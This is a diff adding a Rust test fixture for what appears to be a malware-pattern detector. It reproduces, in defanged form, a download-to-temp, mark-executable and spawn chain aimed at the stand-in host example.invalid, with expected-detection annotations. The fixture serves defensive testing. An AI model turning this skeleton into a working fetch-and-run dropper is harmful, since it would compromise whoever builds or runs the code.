@@ -1,0 +1,18 @@
+// `proc-macro1` 型: 取得 → 一時ディレクトリへの書き込み → 実行権限の付与 → 起動
+//
+// 構造だけを再現したもので，攻撃としては動作しない．URL は解決できない `example.invalid` であり，
+// 取得した内容は使わず，固定のバイト列 (シェルのコメント) を書き込む
+use std::{env, fs, os::unix::fs::PermissionsExt, process::Command};
+
+fn main() {
+    let _ = ureq::get("https://example.invalid/payload").call(); //~ net
+
+    let path = env::temp_dir().join("example"); //~ fs-write
+    // 書き込み先が変数のため，この行は報告されない．上の `temp_dir` で捉える
+    fs::write(&path, b"# placeholder\n").unwrap();
+
+    let permissions = fs::Permissions::from_mode(0o755); //~ set-executable
+    fs::set_permissions(&path, permissions).unwrap(); //~ set-executable
+
+    let _ = Command::new(&path).spawn(); //~ spawn
+}
